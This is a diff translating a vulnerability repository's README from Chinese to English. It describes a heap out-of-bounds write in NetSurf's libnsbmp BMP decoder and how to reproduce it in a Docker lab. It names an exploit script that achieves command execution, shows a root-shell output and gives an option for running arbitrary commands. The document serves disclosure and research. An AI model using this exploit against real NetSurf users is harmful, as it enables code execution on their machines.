@@ -1,10 +1,10 @@
-# NetSurf libnsbmp 堆越界写漏洞
+# NetSurf libnsbmp heap out-of-bounds write
 
-## 漏洞概述
+## Vulnerability Overview
 
-NetSurf 的 BMP 解码库 libnsbmp 用 32 位无符号算术计算行跨距，宽度接近 `INT32_MAX` 的 BMP 使乘法回绕，解码循环把像素写到分配的缓冲区之外；越界写覆盖堆上的图形表面对象，在 Debian i386 包上导致浏览器进程内的任意命令执行。
+libnsbmp is the BMP decoder used by NetSurf. It computes the row stride in 32-bit unsigned arithmetic, so a BMP whose width is close to `INT32_MAX` makes the multiplication wrap and the decode loop writes pixels past the allocated buffer. The out-of-bounds writes overwrite graphics surface objects on the heap, which in the Debian i386 packages gives arbitrary command execution inside the browser process.
 
-## 目录结构
+## Repository Layout
 
 ```text
 .
@@ -21,18 +21,18 @@ NetSurf 的 BMP 解码库 libnsbmp 用 32 位无符号算术计算行跨距，�
         └── exp.py
 ```
 
-| 路径 | 说明 |
+| Path | Description |
 | --- | --- |
-| `docs/REPORT_ZH.md` | 中文分析报告：概述、影响版本、根因、利用分析、修复建议 |
-| `docs/REPORT_EN.md` | 英文分析报告 |
-| `poc/Dockerfile` | Debian i386 镜像，安装 `netsurf-fb` 与 `python3` |
-| `poc/docker-compose.yml` | 单容器编排 |
-| `poc/exp/crash.py` | 最小崩溃 PoC：74 字节 BMP，解码时进程收到 SIGSEGV |
-| `poc/exp/exp.py` | 生成载荷、启动本地 HTTP 服务并按 PIE 基址逐个尝试 |
+| `docs/REPORT_ZH.md` | Chinese analysis report: overview, affected versions, root cause, exploitation analysis, remediation |
+| `docs/REPORT_EN.md` | English analysis report |
+| `poc/Dockerfile` | Debian i386 image with `netsurf-fb` and `python3` |
+| `poc/docker-compose.yml` | Single-container compose file |
+| `poc/exp/crash.py` | Minimal crash PoC: a 74-byte BMP that makes the decoder drop the process with SIGSEGV |
+| `poc/exp/exp.py` | Payload generator, local HTTP server and PIE base sweep |
 
-## 复现命令
+## Reproduction
 
-宿主机只需 Docker，不需要 32 位工具链。
+The host only needs Docker; no 32-bit toolchain is required.
 
 ```sh
 cd poc
@@ -40,14 +40,14 @@ docker compose up -d --build
 docker compose exec target python3 /opt/poc/exp/exp.py
 ```
 
-命中时输出 PIE 基址与被执行的命令结果：
+On a hit the script prints the PIE base and the output of the command:
 
 ```text
 SUCCESS attempt=334 base=0x565a3000
 uid=0(root) gid=0(root) groups=0(root)
 ```
 
-仅证明越界写（netsurf-fb 收到 SIGSEGV）：
+Out-of-bounds write only (`netsurf-fb` terminates with SIGSEGV):
 
 ```sh
 docker compose exec target python3 /opt/poc/exp/crash.py
@@ -57,13 +57,13 @@ docker compose exec target python3 /opt/poc/exp/crash.py
 netsurf-fb exit=-11
 ```
 
-执行其他命令：
+Run a different command:
 
 ```sh
 docker compose exec target python3 /opt/poc/exp/exp.py --cmd 'id > /tmp/win.txt'
 ```
 
-`--cmd` 指定的命令需要写 `/tmp/win.txt`，脚本以该文件作为命中标记。清理环境：
+The command must write `/tmp/win.txt`; the script uses that file as the hit marker. Clean up:
 
 ```sh
 docker compose down -v
